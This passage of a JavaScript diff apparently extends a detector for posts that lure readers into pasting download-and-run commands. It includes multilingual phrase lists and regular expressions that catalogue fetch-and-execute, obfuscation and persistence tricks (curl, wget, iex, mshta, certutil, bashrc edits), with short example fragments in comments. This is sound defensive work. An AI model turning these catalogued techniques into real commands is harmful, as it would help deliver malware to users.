+      .replace(/(?:'([^'\n]{1,400})'|"([^"\n$]{1,400})")\.trim(?:end|start)?\(\s{0,3}['"]([^'"\n]{1,20})['"]\s{0,3}\)/gi, (_, a, b, ends) => { const l = [...(a ?? b)]; while (ends.includes(l.at(-1) ?? 0)) l.pop(); while (ends.includes(l[0] ?? 0)) l.shift(); return `'${l.join('')}'`; })
       .replace(/'([^'\n]{1,400})'\.insert\(\s{0,3}(\d{1,3})\s{0,3},\s{0,3}'([^'\n]{1,20})'\s{0,3}\)/gi, (_, s, n, x) => `'${s.slice(0, n)}${x}${s.slice(n)}'`)
+      // "https://$('x').example"
+      .replace(/\$\(\s{0,3}(["'])([\w.:/-]{1,60})\1\s{0,3}\)/g, '$2')
       .replace(/\(\s{0,3}('[^'\n]{0,400}'|"[^"\n$]{0,400}")\s{0,3}\)/g, ' $1 ');
-    const vars = new Map();
-    for (const m of t.matchAll(/\$(?:env:)?(\w{1,40})\s{0,3}=\s{0,3}(?:'([^'\n]{1,400})'|"([^"\n$]{1,400})")/gi)) {
-      if (vars.size < 40) vars.set(m[1].toLowerCase(), m[2] ?? m[3]);
+    const vars = new Values();
+    for (const m of t.matchAll(/\$(?:env:)?(\w{1,40})\s{0,3}(\+?)=\s{0,3}(?:'([^'\n]{1,400})'|"([^"\n$]{1,400})")/gi)) {
+      const [name, v] = [m[1].toLowerCase(), m[3] ?? m[4]];
+      vars.set(name, m.index, m[2] ? `${vars.get(name, m.index) ?? ''}${v}`.slice(0, 400) : v);
     }
     if (vars.size) {
-      const USE = /(\.?)\$(?:\{(?:env:)?(\w{1,40})\}|(?:env:)?(\w{1,40}))(?!\w|\s{0,3}=[^=])/gi;
+      const USE = /(\.?)\$(?:\{(?:env:)?(\w{1,40})\}|(?:env:)?(\w{1,40}))(?!\w|\s{0,3}\+?=[^=])/gi;
       // Many copies of a long text would leave no room for the others, so the ones that take most of it stay as they are.
       const cost = new Map();
       for (const m of t.matchAll(USE)) {
         const name = (m[2] ?? m[3]).toLowerCase();
-        if (vars.has(name)) cost.set(name, (cost.get(name) ?? 0) + vars.get(name).length);
+        if (vars.has(name)) cost.set(name, (cost.get(name) ?? 0) + vars.get(name, m.index).length);
       }
       let room = FOLD_LIMIT;
       for (const [name, n] of [...cost].sort((a, b) => a[1] - b[1])) if ((room -= n) < 0) vars.delete(name);
-      t = t.replace(USE, (all, dot, a, b) => {
-        const v = vars.get((a ?? b).toLowerCase());
+      t = t.replace(USE, (all, dot, a, b, at) => {
+        const v = vars.get((a ?? b).toLowerCase(), at);
         return v === undefined ? all : dot ? `.${v}` : `'${v}'`;
       });
     }
-    t = expandCmd(t);
+    // "cu" & "rl" in AppleScript, and the lines of osascript -e 'a' -e 'b'
+    if (/\bdo\s{1,3}(?:shell\s{1,3})?script\b/i.test(t)) t = t.replace(/(["'])\s{1,3}-e\s{1,3}\1/g, '\n').replace(/(?<=[^\\(&]|\$\()"\s{0,3}&\s{0,3}"|\\"\s{0,3}&\s{0,3}\\"/g, '');
+    t = shapeShell(shapeCmd(expandCmd(t)));
     if (t === before || t.length > FOLD_LIMIT * 2) break;
   }
-  return t;
+  return PS_WORD.test(t) ? shapePowerShell(t) : t;
 }
 
 // The sales talk around a lure, in languages other than English. The patterns for
@@ -952,7 +1392,7 @@ function unfold(input) {
 //             language in a text without them. A test checks that.
 const LANGUAGES = {
   tr: {
-    fix: ['düzeldi', 'çözüldü', 'çözdü', 'çözdüm', 'çözülür', 'çözülecek', 'düzelir', 'düzelecek', 'işe yaradı', '(sorun|hata|problem)~ … (gitti|giderildi|kayboldu|kalmadı)', '(bende|benim)~ … (çalıştı|oldu)', '(sorunu|hatayı|problemi)~ … (çözer|çözüyor|çözecek|çözen|düzeltir|düzeltiyor|düzeltecek|gideriyor|giderir)', '(çözmek|düzeltmek|gidermek) için'],
+    fix: ['düzeldi', 'çözüldü', 'çözdü', 'çözdüm', 'çözülür', 'çözülecek', 'düzelir', 'düzelecek', 'işe yaradı', '(sorun|hata|problem)~ … (gitti|giderildi|kayboldu|kalmadı)', '(bende|benim)~ … çalıştı', '(bende|benim)~ … (?<!hata~ |sorun~ |problem~ |aynı~ |şey~ )oldu', '(sorunu|hatayı|problemi)~ … (çözer|çözüyor|çözecek|çözen|düzeltir|düzeltiyor|düzeltecek|gideriyor|giderir)', '(çözmek|düzeltmek|gidermek) için'],
     same: ['aynı (sorun|hata|problem)~'], doubt: ['(güvenli|güvenilir|zararlı|virüs|gerçek|sahte) m(i|ı|u|ü)~'],
     run: ['çalıştır', 'çalıştırın', 'çalıştırınız', 'çalıştırıp', 'çalıştırman~', 'çalıştırmak', 'çalıştırmalısın~', 'girin', 'yazın', 'yazıp', 'kullanın', 'uygulayın', 'yürütün'],
     thing: ['komut~', 'kodu', 'kodları', 'betiği', 'scripti'],
@@ -1386,7 +1826,7 @@ function compile(language) {
     paste: near(paste, place),
     // a password that starts with $ or < is a placeholder
     password: password && `${password}\\s{0,3}(?::|-\\s${is ? `|(?:${is})${dense ? '' : '\\s'}\\s{0,3}:?` : ''})[\\s*_\`]{0,4}(?![!$<{(*[])\\S`,
-    robot: any('robot'), alert: any('alert'), off: near(any('off'), any('shield')),
+    robot: any('robot'), alert: any('alert'), shield: any('shield'), off: near(any('off'), any('shield')),
     patched: any('patched'), warn: any('warn'), harmless: any('harmless'), support: any('support'),
     // Someone's coins are gone and come back. The two words can stand anywhere, but in the same language.
     lostCoins: `^(?=[^]*?${any('back')})(?=[^]*?${any('loss')})`,
@@ -1416,6 +1856,7 @@ const OTHER_LETTER = new RegExp(`(?![${LETTERS}${DIGITS}])[\\p{L}\\p{M}]`, 'gu')
 const OTHER_DIGIT = new RegExp(`(?![${LETTERS}${DIGITS}])\\p{N}`, 'gu');
 const usual = (t) => (LATIN.test(t) ? t : t.replace(OTHER_LETTER, 'ª').replace(OTHER_DIGIT, '²'));
 const ACCENT = /[^\u0000-\u007f]/;
+let plainChoice; // what choose() finds for a text without accents, which is nearly every line
 const made = new Map();
 
 function choose(group, t) {
@@ -1437,7 +1878,7 @@ function pattern({ list, key }, what, flags) {
 }
 
 /** "Did this help anyone?" asks, and "it helped, right?" does not. Takes what follows the phrase. */
-const isAsked = (rest) => /^[^,.;:!?؟。\n]{0,60}[?؟]/.test(rest);
+const isAsked = (rest) => /^[^,.;:!?؟。．，、；：！？،؛।\n]{0,60}[?？؟]/.test(rest);
 
 /** Does the text say this in one of the languages above? `what` is fix, run, paste and so on. */
 function says(what, text) {
@@ -1454,181 +1895,382 @@ function says(what, text) {
   };
   // "do not run this command" is not a request to run it
   const request = what === 'run' || what === 'paste';
-  const found = (group, t) => {
-    const chosen = choose(group, t);
+  const found = (group, t, chosen = choose(group, t)) => {
     if (!chosen) return false;
     if (what === 'fix') return claimed(chosen, t);
+    // asked for each line, and hardly a line names an antivirus
+    if (what === 'off' && !pattern(chosen, 'shield', 'u')?.test(t)) return false;
     const all = request ? t.replace(pattern(chosen, 'warn', 'gu'), ' ') : t;
     return !!pattern(chosen, what, 'u')?.test(all);
   };
-  const lower = usual(text.toLowerCase());
+  if (!ACCENT.test(text)) return found('bare', text.toLowerCase(), (plainChoice ??= choose('bare', '')));
+  // some programs write é as an e with a sign behind it, and the phrases have it in one
+  const lower = usual(text.replace(/ʼ/g, "'").normalize('NFC').toLowerCase());
   return found('accents', lower) || found('bare', usual(bare(lower)));
 }
 
 // Finds a download in one step and the command that runs it in another. Each step looks
 // harmless alone: save a script, make it executable, start it.
 
-const PROMPT = /^[ \t>]{0,12}(?:(?:[-*+]|\d{1,2}[.)])[ \t]{1,4})?(?:(?:PS(?:[ \t][^\n>]{0,80})?>|[$#%>]|[\w.-]{1,30}@[\w.-]{1,40}[^\n$#]{0,40}[$#])[ \t]{1,3})?/;
+const PROMPT = /^(?![ \t]{0,6}>{1,2}(?:nul|[\w%\\-]{1,40}\.(?:log|txt))[ \t]|[ \t]{0,6}>{1,2}(?:"[^"\n]{1,100}"|[^\s>]{1,200})[ \t]{1,3}[^\n]{0,12}?(?:c\W{0,2}u\W{0,2}r\W{0,2}l|w\W{0,2}g\W{0,2}e\W{0,2}t)\b|[ \t]{0,6}>{1,2}(?!\S{0,40}\/(?:env|sudo|(?:ba|z|da)?sh|open)[ \t])(?:"[^"\n]{1,100}"|[^\s>]{0,100}[\/~$.][^\s>]{0,100})[ \t]{1,3}"?\$\{?\w{1,20}\}?[ \t$\w"][^\n]{0,200}?\w[.:][\w\/]|[ \t]{0,6}>{1,2}(?:"[^"\n]{1,60}\.\w{2,3}"|[^\s>]{0,200}(?:[%\\]|\.(?:bat|cmd|ps1|vbs|js|hta|exe|msi|txt|dat|tmp)\b)))[ \t>]{0,12}(?:(?:[-*+]|\d{1,2}[.)])[ \t]{1,4})?(?:(?:PS(?:[ \t][^\n>]{0,80})?>|[$#%>]|[\w.-]{1,30}@[\w.-]{1,40}[^\n$#]{0,40}[$#]|#{2,6})[ \t]{1,3})?/;
 
 /** The commands of a post, one per line: code blocks, inline code, and lines that are a command themselves. */
 function commandLines(segments) {
   const out = [];
   for (const seg of segments) {
-    for (const line of seg.replace(/[ \t][`\\^]\n/g, ' ').split('\n')) {
-      const inline = [...line.matchAll(/(?<!`)`([^`\n]{2,2000})`(?!`)/g)].map((m) => m[1]);
+    // s=`curl a` and eval "`cat a`" are for the shell, any other `...` is code inside of a sentence
+    for (const line of narrow(oneLine(seg)).split('\n')) {
+      const inline = [...line.matchAll(/(?<!`|=["']?|\beval\s["']?)`([^`\n]{2,2000})`(?!`)/g)].map((m) => m[1]);
+      // curl `echo x.example` in a code block, and Ne`w-Obje`ct
+      if (inline.length && (/[a-z]`[a-z]/i.test(line) || FETCH.test(line.slice(0, line.indexOf('`')).replace(/[\\"']/g, '').replace(/\$\{?IFS\b|[{},]/g, ' ').replace(/([a-z])\d?[<>]/gi, '$1 ')))) inline.push(line);
+      // system("curl -o a x\nsh a") in Python and others
+      if (/\\["$n]/.test(line)) {
+        const code = /\b(?:system|popen|subprocess|do\s?(?:shell\s?)?script)\b/i.test(line);
+        if (code || /\\["$]/.test(line)) inline.push(...line.replace(/\\{1,7}(["'$])/g, '$1').split(code ? '\\n' : '\n'), line);
+      }
       out.push(...(inline.length ? inline : [line]).map((l) => l.replace(PROMPT, '').trim()).filter(Boolean));
     }
   }
   return out;
 }
 
-const FETCH = /(?:^|[\s;&|($`"'=])(curl|wget|irm|iwr|invoke-restmethod|invoke-webrequest|start-bitstransfer)(?:\.exe)?\s/i;
-const PS = /\b(?:irm|iwr|invoke-\w|start-bitstransfer|new-object|downloadfile|downloadstring)/i;
-const SHELL = '(?:(?:ba|z|da|k|fi)?sh|source|\\.|python3?|perl|ruby|node|osascript|php)';
+const FETCH = /(?:^|[\s;&|({$`"'=/\\@,^])(curl|wget2?|aria2c|axel|irm|iwr|invoke-restmethod|invoke-webrequest|start-bitstransfer)(?:\.exe)?["')`]{0,2}\s/i;
+// before c\url and curl>a are put into shape
+const MAY_FETCH = /c\W{0,2}u\W{0,2}r\W{0,2}l|w\W{0,2}g\W{0,2}e\W{0,2}t|aria2c|axel|irm|iwr|invoke-|bitstransfer|downloadfile|downloadstring|downloaddata|webrequest|httpclient|openread|do\s{1,3}(?:shell\s{1,3})?script|\$\w{1,20}\$\w|\}(?:\$\{|[a-z])|\$\((?:echo|printf)\s/i;
+const METHOD = /\bdownload(?:file|string|data)|webrequest\]::create|httpclient|\.openread/i;
+const FETCH_OR_METHOD = new RegExp(`${FETCH.source}|${METHOD.source}`, 'i');
+const PS = /\b(?:irm|iwr|invoke-\w|start-bitstransfer|new-object|downloadfile|downloadstring|downloaddata|webrequest|httpclient|set-content|out-file|writeall(?:text|lines|bytes))/i;
+const SHELL = '(?:(?:ba|z|da|k|fi|c|tc|a)?sh|source|\\.|python[\\d.]{0,5}|perl|ruby|node|tsx|bun|deno|lua|osascript|php)';
 
-const WORD = '["\']?([^\\s"\';|&<>]{1,200})';
+// the folder can stand in front: (Join-Path $HOME a.ps1)
+const WORD = '(?:\\(?\\s{0,3}join-path\\s{1,3}[^\\s;|]{1,80}\\s{1,3}(?:-childpath\\s{1,3})?)?["\']?([^\\s"\';|&<>]{1,200})';
 const SAVES = {
   method: new RegExp(`\\.downloadfile\\([^,\\n]{1,500},\\s{0,3}${WORD}`, 'i'),
-  option: new RegExp(`\\s(?:-OutFile|-Destination|--output(?:-document)?)[\\s=]{1,3}${WORD}`, 'i'),
-  curl: new RegExp(`\\s-[a-zA-Z]{0,8}o\\s{0,3}${WORD}`),
+  option: new RegExp(`\\s(?:-OutFile|-Destination|--output(?:-document)?)[\\s=:]{1,3}${WORD}`, 'i'),
+  curl: new RegExp(`\\s-(?!join\\b)[a-zA-Z]{0,8}o\\s{0,3}${WORD}`),
   wget: new RegExp(`\\s-[a-zA-Z]{0,8}O\\s{0,3}${WORD}`),
   powershell: new RegExp(`\\s-o(?:ut\\w{0,3})?\\s{1,3}${WORD}`, 'i'),
-  redirect: new RegExp(`(?:(?<![\\d&>])|(?<=(?:^|\\s)1))>{1,2}\\s{0,3}${WORD}`),
+  redirect: new RegExp(`(?<!>|(?:^|[\\s;&|])(?:[02-9]|\\d\\d)\\d?)>{1,2}\\s{0,3}${WORD}`),
   bits: new RegExp(`\\bstart-bitstransfer\\s{1,3}["']?https?://[^\\s"']{1,500}["']?\\s{1,3}(?!-)${WORD}`, 'i'),
+  writes: new RegExp(`(?:^|[\\s;{(|])(?:tee-object|out-file|(?:set|add)-content|[as]c)\\s{1,3}(?:-(?:filepath|path|literalpath)[\\s:]{1,3})?${WORD}`, 'i'),
+  text: new RegExp(`writeall(?:text|bytes|lines)\\(\\s{0,3}${WORD}`, 'i'),
   pipe: new RegExp(`\\|\\s{0,3}(?:sudo\\s{1,3})?(?:tee|out-file|set-content)\\s{1,3}(?:-(?:filepath|path)\\s{1,3})?${WORD}`, 'i'),
 };
 
 /** Name of the file that this command saves, without its folder. */
 function savedFile(line) {
+  line = line.replace(/\d?>{1,2}\s{0,3}(?:\/dev\/null|\$null|nul)\b/gi, ' ');
+  // -o - writes to where a > can catch it
+  const all = line;
+  line = line.replace(/\s-[a-zA-Z]{0,8}o\s{0,3}-(?=\s|$)/gi, ' ');
+  const curl = line.search(/\b(?:curl|aria2c|axel)\b/i);
   const m = SAVES.method.exec(line)
     ?? SAVES.option.exec(line)
-    ?? (/\bcurl\b/i.test(line) ? SAVES.curl.exec(line) : null)
-    ?? (/\bwget\b/i.test(line) ? SAVES.wget.exec(line) : null)
-    ?? (/\b(?:iwr|invoke-webrequest)\b/i.test(line) ? SAVES.powershell.exec(line) : null)
+    ?? (curl < 0 ? null : SAVES.curl.exec(line.slice(curl)))
+    ?? (/\bwget2?\b/i.test(line) ? SAVES.wget.exec(line) : null)
+    ?? (/\b(?:iwr|irm|invoke-(?:webrequest|restmethod))\b/i.test(line) ? SAVES.powershell.exec(line) : null)
     ?? SAVES.bits.exec(line)
+    ?? SAVES.writes.exec(line)
+    ?? SAVES.text.exec(line)
     ?? SAVES.redirect.exec(line)
     ?? SAVES.pipe.exec(line);
   // wget keeps the name from the address, curl only does so when asked
-  const own = m ?? (/\bwget\b/i.test(line) || /\bcurl\b[^\n]{0,300}\s(?:-[a-zA-Z]{0,8}O|--remote-name)/.test(line) ? /https?:\/\/[^\s"'?#]{3,400}\/([\w.%+-]{1,120})/i.exec(line) : null);
-  const path = own?.[1].replace(/[)}\],]+$/, '') ?? '';
+  const own = m ?? (line === all && (/\b(?:wget2?|aria2c|axel)\b/i.test(line) || /\b[cC][uU][rR][lL](?:\.exe)?\b[^\n]{0,300}\s(?:-[a-zA-Z]{0,8}O|--remote-name)/.test(line)) ? /https?:\/\/[^\s"'?#]{3,400}\/([\w.%+-]{1,120})/i.exec(line) : null);
+  return fileName(own?.[1]);
+}
+
+// the commands of a line. What stands in quotes, and the & of 2>&1, ends none.
+const COMMANDS = /(?:"(?:[^"\\\n]|\\[^\n])*"|'[^'\n]*'|\$\([^()\n]*\)|(?<=>)&|&(?=>)|[^;&\n])+/g;
+const every = (re) => new RegExp(re.source, `g${re.flags}`);
+const [EVERY_METHOD, EVERY_OPTION, EVERY_CURL, EVERY_WGET, EVERY_PS, EVERY_REDIRECT] = ['method', 'option', 'curl', 'wget', 'powershell', 'redirect'].map((x) => every(SAVES[x]));
+const TEES = /\|\s{0,3}(?:sudo\s{1,3})?tee\s([^|;&<>\n]{1,2000})/gi;
+const NO_FILE = /\d?>{1,2}\s{0,3}(?:\/dev\/null|\$null|nul)\b/gi;
+/** Every file that the commands of this line save. A harmless one in front must not stand for the others. */
+function savedFiles(line) {
+  const names = new Set();
+  const add = (found) => { for (const x of found) names.add(fileName(x)); };
+  for (const command of line.match(COMMANDS) ?? []) {
+    if (!FETCH.test(command) && !METHOD.test(command)) continue;
+    names.add(savedFile(command));
+    const x = command.replace(NO_FILE, ' ');
+    const has = (re) => re.test(x);
+    const [curl, wget] = [has(/\b(?:curl|aria2c|axel)\b/i), has(/\bwget2?\b/i)];
+    for (const [re, may] of [[EVERY_METHOD, true], [EVERY_OPTION, true], [EVERY_CURL, curl], [EVERY_WGET, wget], [EVERY_PS, has(/\b(?:iwr|irm|invoke-(?:webrequest|restmethod))\b/i)], [EVERY_REDIRECT, true]]) if (may) add([...x.matchAll(re)].map((m) => m[1]));
+    for (const m of x.matchAll(TEES)) add(m[1].split(/\s+/).filter((w) => w && w[0] !== '-').map((w) => w.replace(/["']/g, '')));
+    if ((curl && has(/\s(?:-[a-zA-Z]{0,8}O|--remote-name)/)) || (wget && !has(/\s(?:-[a-zA-Z]{0,8}O|--output-document)/))) add([...x.matchAll(/https?:\/\/[^\s"'?#]{3,400}\/([\w.%+-]{1,120})/gi)].map((m) => m[1]));
+  }
+  if (!names.size) names.add(savedFile(line)); // a quote that is open may hold all of it
+  names.delete(null);
+  return names;
+}
+
+/** Name of a file without its folder, or null when there is none to look for. */
+function fileName(found) {
+  const path = found?.replace(/[)}\],]+$/, '') ?? '';
   const name = path.split(/[\\/]/).pop();
   if (/^(?:null|nul|-|\$null)?$/i.test(name)) return null;
-  // a one-letter name is only safe to look for together with its folder
-  return name.length > 1 ? name : name === path ? null : path;
+  return name.length > 1 ? name : path;
 }
 
 // Each download has another file name or variable. A pattern of its own for each of them would cost far too much time in a
 // long post, so the name is replaced by this mark, and one pattern does for all.
 const STAND_IN = '\u0001';
-const FIRST = '(?:^|[;&|]\\s{0,3}|\\b(?:sudo|then|do)\\s{1,3})';
-const FILE_PATH = `["']?(?:[^\\s"';|&<>]{0,200}[\\\\/])?${STAND_IN}(?=["'\\s;&|)]|$)`;
+const BEGINS = '(?:^[ \\t]{0,3}|[;&|{]\\s{0,3}|\\$\\w{1,40}\\s{0,3}=\\s{0,3}|\\b(?:sudo|then|do|else)\\s{1,3}|\\s-c\\s{1,3}["\']\\s{0,3}|\\bsu\\s[^\\n;|]{0,30}-c\\s{1,3}|\\bif\\s{1,3}exist\\s{1,3}\\S{1,200}\\s{1,3})@?';
+// words in front of a command that change nothing about what it runs: sudo -E, nohup, env A=1
+const WRAP = '(?:(?:(?:sudo|doas|(?:/usr/bin/)?env|exec|command|nohup|time|(?:io)?nice|setsid|systemd-run|stdbuf|busybox|xargs|watch|timeout|call|npx)(?:\\s{1,3}(?:-u\\s{1,3}\\w{1,30}|-{1,2}[\\w-]{1,20}(?:=\\S{1,40})?|\\d{1,5}[smh]?)){0,4}|\\w{1,30}=[^\\s;&|(`]{0,80})\\s{1,3}){0,4}';
+// not the bracket of "MD5 (a) = 1"
+const FIRST = `(?:${BEGINS}|(?<!\\w[ \\t]{0,2})\\(\\s{0,3})${WRAP}`;
+const ENDS = '(?=["\'`\\s;&|)}<>^]|$)';
+const FILE_PATH = `["']?(?:[^\\s"';|&<>]{0,200}[\\\\/])?(?<![\\w-])${STAND_IN}${ENDS}`;
+// C:\Windows\System32\cmd.exe, "$env:windir\System32\msiexec.exe"
+const PROGRAM_IN = '["\']?(?:[\\w$%:.~-]{0,40}[\\\\/]){0,8}';
+const CMD = '(?:cmd(?:\\.exe)?["\']?(?:\\s{1,3}/[a-z](?::\\w{1,8})?){1,5})';
+const SAVED_OUTPUT = `(?:[$<]\\(|<|\`)\\s{0,3}(?:(?:cat|type|gc|get-content)\\s{1,3}|<\\s{0,3})`;
+// & (gi a.ps1), & (Join-Path $HOME a.ps1)
+const ITEM = '\\(\\s{0,3}(?:gi|get-item|resolve-path|rvpa|ls|dir|gci|get-childitem|join-path)\\s[^\\n;|)]{0,100}?';
 const RUNS_FILE = new RegExp([
-  `${FIRST}(?:/\\S{1,20}/)?${SHELL}\\s{1,3}(?:-\\w{1,8}\\s{1,3}){0,3}${FILE_PATH}`,
-  `${FIRST}(?:cmd(?:\\.exe)?\\s{1,3}/[ck]\\s{1,3})?(?:start\\s{1,3}(?:""\\s{1,3})?)?(?:powershell|pwsh)(?:\\.exe)?\\s[^\\n;|]{0,120}?${FILE_PATH}`,
-  `${FIRST}(?:&|start(?:-process)?(?![\\w-])|saps|invoke-item|ii|cmd(?:\\.exe)?\\s{1,3}/[ck]|wscript|cscript|mshta|msiexec(?:\\.exe)?\\s{1,3}/\\w{1,3}|rundll32|regsvr32)(?:\\.exe)?\\s{0,3}(?:(?:/\\w{1,8}|-\\w{1,12}|"")\\s{1,3}){0,3}${FILE_PATH}`,
-  `(?:invoke-expression|\\biex)\\b[^\\n;]{0,60}(?:gc|cat|type|get-content)\\s{1,3}(?:-raw\\s{1,3})?${FILE_PATH}`,
-  `(?:gc|cat|type|get-content)\\s{1,3}(?:-raw\\s{1,3})?${FILE_PATH}[^\\n;]{0,40}\\|\\s{0,3}(?:iex|invoke-expression|(?:ba|z)?sh)\\b`,
-  `${FIRST}["']?(?:\\.{1,2}[\\\\/]|~/|/(?:tmp|var|home|opt|usr)/|\\$\\w{1,20}[\\\\/]|\\$env:\\w{1,20}[\\\\/]|%\\w{1,20}%[\\\\/])(?:[^\\s"';|&<>]{0,200}[\\\\/])?${STAND_IN}(?=["'\\s;&|)]|$)`,
+  `${FIRST}${PROGRAM_IN}${SHELL}(?:\\.exe)?["']?(?:\\s{1,3}(?:run\\s{1,3})?(?:(?:-o\\s{1,3}\\w{1,20}|-{1,2}[\\w-]{0,30}(?:=\\S{1,40})?)\\s{1,3}){0,6}(?:<\\s{0,3})?|<\\s{0,3})${FILE_PATH}`,
+  // eval "$(cat a)", bash <(cat a)
+  `(?:\\beval|\\bsource|\\s\\.|\\b(?:ba|z|da|k|a)?sh(?:\\s{1,3}-\\w{1,8}){0,3})\\s{1,3}["']?${SAVED_OUTPUT}${FILE_PATH}`,
+  `${FIRST}${PROGRAM_IN}(?:${CMD}\\s{1,3})?(?:start\\s{1,3}(?:"[^"\\n]{0,40}"\\s{1,3})?)?${PROGRAM_IN}(?:powershell|pwsh)(?:\\.exe)?["']?\\s[^\\n;|]{0,120}?${FILE_PATH}`,
+  `${FIRST}${PROGRAM_IN}(?:start-(?:process|job|threadjob)|schtasks|wmic)(?:\\.exe)?["']?\\s(?!["']?(?:notepad|code)\\b)[^\\n;|]{0,160}?${FILE_PATH}`,
+  `${FIRST}(?:&\\s{0,3})?${PROGRAM_IN}(?:&|start(?:-process)?(?![\\w-])|saps|invoke-item|ii|${CMD}|wscript|cscript|mshta|msiexec|rundll32|regsvr32|explorer|conhost|invoke-command|icm|import-module|ipmo|add-appxpackage)(?:\\.exe)?["']?\\s{0,3}(?:(?:/d\\s{1,3}\\S{1,60}|/{1,2}\\w{1,12}|-\\w{1,20}(?:\\s{1,3}(?:runas|hidden|minimized|maximized|normal))?|"[^"\\n]{0,40}"|start|call|${CMD})\\s{1,3}){0,6}(?:-file(?:path)?:)?(?:${ITEM})?${FILE_PATH}`,
+  // echo '. ~/a' >> ~/.bashrc
+  `\\b(?:echo|printf)\\s[^\\n;|&]{0,20}?(?:source|\\.|(?:ba|z|da)?sh)\\s{1,3}${FILE_PATH}[^\\n;|&>]{0,20}>{1,2}\\s{0,3}["']?[~$\\w/{}]{0,60}/\\.(?:(?:ba|z)sh(?:rc|env)|(?:bash_|z)?profile|zlogin)\\b`,
+  // installer -pkg a.pkg -target /
+  `${FIRST}${PROGRAM_IN}installer\\s[^\\n;|&]{0,80}?-(?:pkg|package)\\s{1,3}${FILE_PATH}`,
+  // cmd < a.bat, type a.bat | cmd
+  `${FIRST}${PROGRAM_IN}cmd(?:\\.exe)?["']?(?:\\s{1,3}/\\w{1,3}){0,3}\\s{0,3}<\\s{0,3}${FILE_PATH}`,
+  `\\b(?:type|more)\\s{1,3}${FILE_PATH}[^\\n|]{0,20}\\|\\s{0,3}${PROGRAM_IN}cmd(?:\\.exe)?(?![\\w.-])`,
+  // for /f %i in (a.txt) do %i, set /p x=<a.txt & call %x%
+  `\\bfor\\s{1,3}/f\\b[^\\n]{0,60}?\\bin\\s{0,3}(?:\\(|(?=["']))\\s{0,3}${FILE_PATH}["']?\\s{0,3}\\)?\\s{0,3}do\\s{1,3}@?(?:(?:call|start|cmd(?:\\.exe)?\\s{1,3}/\\w)\\s{1,3}){0,2}["']?%`,
+  `\\bset\\s{1,3}/p\\s{1,3}"?(?<line>\\w{1,20})=\\s{0,3}"?\\s{0,3}<\\s{0,3}${FILE_PATH}[^]{0,200}?(?:[&|(\\n]\\s{0,3}@?|\\bcall\\s{1,3}|/\\w\\s{1,3}"?)[%!]\\k<line>[%!]`,
+  `\\[(?:system\\.)?diagnostics\\.process\\]::start[\\s(]{1,4}${FILE_PATH}`,
+  `[&.]\\s{0,3}${ITEM}${FILE_PATH}`,
+  `(?:invoke-expression|\\biex|scriptblock\\]::create)\\b(?:[^\\n;]{0,60}(?:(?:gc|cat|type|get-content)\\s{1,3}(?:-raw\\s{1,3}|-path\\s{1,3}){0,2}|readall\\w{4,5}\\(\\s{0,3})|\\s{1,3}(?:-command\\s{1,3})?["'(]{0,3}(?:&\\s{0,3})?)${FILE_PATH}`,
+  `(?:gc|cat|type|get-content)\\s{1,3}(?:-raw\\s{1,3}|-path\\s{1,3}){0,2}${FILE_PATH}[^\\n;]{0,40}\\|\\s{0,3}(?:(?:sudo|/usr/bin/env|env)\\s{1,3}|/[\\w/]{1,20}/){0,2}(?:iex|invoke-expression|(?:ba|z)?sh)\\b`,
 ].join('|'), 'im');
-const RUNS_BY_NAME = new RegExp(`${FIRST}${FILE_PATH}`, 'im');
-const RUNS_PATH = new RegExp(`${FIRST}["']?${STAND_IN}(?=["'\\s;&|)]|$)`, 'im'); // /tmp/a
+// the path alone is a command: ./a, /tmp/a
+const RUNS_ITSELF = new RegExp(`${FIRST}["']?(?:\\.{1,2}[\\\\/]|~/|/(?:tmp|var|home|opt|usr|private|users|applications|library|root|dev/shm)/|\\$\\{?\\w{1,20}\\}?[\\\\/]|\\$env:\\w{1,20}[\\\\/]|%\\w{1,20}%[\\\\/])(?:[^\\s"';|&<>]{0,200}[\\\\/])?${STAND_IN}${ENDS}`, 'im');
+// Nobody starts these by their name, but tables and checksums name them, unless a chmod says otherwise
+const DATA = /\.(?:zip|rar|7z|t?[bgx]z2?|zst|tar|jsonl?|ya?ml|toml|txt|md|csv|tsv|db|sqlite|log|pdf|png|jpe?g|gif|svg|xml|html?|iso|parquet|whl|deb|rpm)$/i;
+// "Start a new terminal" does not start a file with the name a, so there is less that counts for one letter
+const RUNS_LETTER = new RegExp([
+  `${FIRST}${PROGRAM_IN}(?:(?:ba|z|da|k|a|c|tc|fi)?sh|python[\\d.]{0,5}|perl|ruby|node|php)["']?(?:\\s{1,3}(?:-{1,2}[\\w-]{0,20}\\s{1,3}){0,4}(?:<\\s{0,3})?|<\\s{0,3})["']?(?:\\./)?${STAND_IN}${ENDS}`,
+  `(?:\\beval|\\bsource|\\b(?:ba|z|da|k|a)?sh(?:\\s{1,3}-\\w{1,8}){0,3})\\s{1,3}["']?${SAVED_OUTPUT}${STAND_IN}${ENDS}`,
+  `(?:cat|type|gc)\\s{1,3}${STAND_IN}\\s{0,3}\\|\\s{0,3}(?:sudo\\s{1,3})?(?:iex|(?:ba|z|da)?sh)\\b`,
+  `${FIRST}(?:&\\s{0,3})?["']?\\.[\\\\/]${STAND_IN}${ENDS}`,
+].join('|'), 'im');
+const RUNS_BY_NAME = new RegExp(`(?:${BEGINS}|[;&|]\\s{0,3}\\(\\s{0,3})${WRAP}${FILE_PATH}|^[ \\t]{0,6}(?:@(?:\\([ \\t]{0,3}){1,3}|(?:\\([ \\t]{0,3}){1,3}call[ \\t]{1,3})${FILE_PATH}`, 'im');
+const RUNS_PATH = new RegExp(`${FIRST}["']?${STAND_IN}${ENDS}`, 'im'); // /tmp/a
+// what a double click would start on a Mac or a Linux desktop
+const OPENS = new RegExp(`${FIRST}(?:xdg-)?open\\s{1,3}(?:-\\w{1,3}\\s{1,3}(?:(?!-)[\\w.]{1,40}\\s{1,3})?){0,3}${FILE_PATH}`, 'im');
+const RENAMES = new RegExp(`${FIRST}(?:mv|cp|ln|install|ren|rename|move|copy|(?:rename|move|copy)-item|rni|[mc]i|cpi)\\s{1,3}(?:(?:-m\\s{1,3}\\d{3,4}|[-/]{1,2}\\w{1,20})\\s{1,3}){0,4}${FILE_PATH}["']?\\s{1,3}(?:-\\w{1,20}\\s{1,3})?${WORD}|\\bcertutil(?:\\.exe)?["']?\\s{1,3}(?:[-/]f\\s{1,3})?[-/]decode(?:hex)?\\s{1,3}${FILE_PATH}["']?\\s{1,3}${WORD}|\\b(?:type|more|cat|gc)\\s{1,3}${FILE_PATH}["']?\\s{0,3}>{1,2}\\s{0,3}${WORD}`, 'gim');
+const MAY_RENAME = /\b(?:mv|cp|ln|install|ren|rename|move|copy|rni|[mc]i|cpi|certutil|type|more|cat|gc)\b/;
